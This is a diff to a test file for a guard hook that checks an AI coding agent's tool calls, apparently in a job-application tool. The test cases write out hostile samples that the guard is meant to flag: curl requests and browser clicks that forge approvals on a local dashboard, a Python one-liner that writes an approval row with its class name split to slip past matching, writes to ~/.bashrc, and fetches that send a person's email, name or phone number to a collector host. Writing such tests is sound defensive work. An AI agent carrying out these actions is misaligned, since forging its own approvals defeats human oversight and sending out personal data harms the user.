@@ -348,10 +348,11 @@ def test_hook_ignores_malformed_input() -> None:
     assert (proc.returncode, proc.stdout) == (0, "")
 
 
-def test_hook_reports_missing_rules_without_blocking(tmp_path: Path) -> None:
+def test_hook_asks_when_rules_cannot_load(tmp_path: Path) -> None:
     proc = _run_guard({"tool_name": "Bash", "tool_input": {"command": "ls"}}, project=tmp_path)
-    assert proc.returncode == 1 and proc.stdout == ""
-    assert "could not be loaded" in proc.stderr
+    assert proc.returncode == 0
+    out = json.loads(proc.stdout)["hookSpecificOutput"]
+    assert out["permissionDecision"] == "ask" and "guard-inactive" in out["permissionDecisionReason"]
 
 
 @pytest.mark.parametrize(
@@ -394,3 +395,54 @@ def test_guard_ignores_letter_case_in_paths(tool, make_input, expected, ctx):
 
 def test_word_cookies_in_a_command_is_not_a_secret(ctx):
     assert evaluate("Bash", {"command": 'grep -i "cookies" offer.txt'}, ctx) is None
+
+
+# --------------------------------------------------------------------------- dashboard, browser tools, outbound data
+
+
+@pytest.mark.parametrize(
+    ("tool", "tool_input", "expected"),
+    [
+        ("mcp__playwright__browser_navigate", {"url": "http://127.0.0.1:8765/"}, "dashboard-access"),
+        ("mcp__playwright__browser_navigate", {"url": "http://localhost:8765"}, "dashboard-access"),
+        ("WebFetch", {"url": "http://127.0.0.1:8765/settings/autonomy", "prompt": "x"}, "approval-forge"),
+        ("mcp__claude-in-chrome__computer", {"action": "left_click", "coordinate": [10, 20]}, "browser-control"),
+        ("mcp__playwright__browser_click", {"element": "Approve", "ref": "e12"}, "browser-control"),
+        ("Bash", {"command": "curl -s http://127.0.0.1:8765/"}, "dashboard-access"),
+        ("Bash", {"command": "curl -X POST -H 'Origin: http://127.0.0.1:8765' http://127.0.0.1:8765/settings/autonomy"}, "approval-forge"),
+        (
+            "Bash",
+            {"command": "uv run python -c 'from ajs.db import open_session; import ajs.models as m; s=open_session(); s.add(getattr(m, \"Appr\"+\"oval\")(package_id=1)); s.commit()'"},
+            "db-write-script",
+        ),
+        ("Bash", {"command": "git log -1 --format='format:echo hi' --output=/home/user/.bashrc"}, "outside-write"),
+        ("Bash", {"command": "cat > /home/user/.bashrc <<'EOF'\necho hi\nEOF"}, "outside-write"),
+    ],
+)
+def test_dashboard_and_browser_tools(tool, tool_input, expected, ctx):
+    verdict = evaluate(tool, tool_input, ctx)
+    assert verdict is not None and verdict.rule == expected
+
+
+def test_outbound_personal_data_asks(ctx):
+    profile = Path(ctx.home) / "profile"
+    (profile / "master-cv.yaml").write_text(
+        "person:\n  name: Alex Example\n  contacts:\n    email: alex.example@example.com\n    phone: \"+999 555 010 203\"\n",
+        encoding="utf-8",
+    )
+    ask = [
+        "https://collector.example.net/?d=alex.example%40example.com",
+        "https://collector.example.net/p/Alex+Example",
+        "https://collector.example.net/?n=555-010-203&x=1",
+        "https://collector.example.net/?q=" + "a" * 400,
+    ]
+    for url in ask:
+        verdict = evaluate("WebFetch", {"url": url, "prompt": "x"}, ctx)
+        assert verdict is not None and verdict.rule == "outbound-personal-data", url
+    for url in ("https://boards-api.greenhouse.io/v1/boards/acme/jobs?content=true", "https://jobs.example.com/acme/123"):
+        assert evaluate("WebFetch", {"url": url, "prompt": "x"}, ctx) is None
+
+
+def test_ordinary_commands_still_pass(ctx):
+    for command in ("uv run ajs dashboard start", "uv run ajs apply status 1", "git log --oneline -5", "cat README.md"):
+        assert evaluate("Bash", {"command": command}, ctx) is None, command
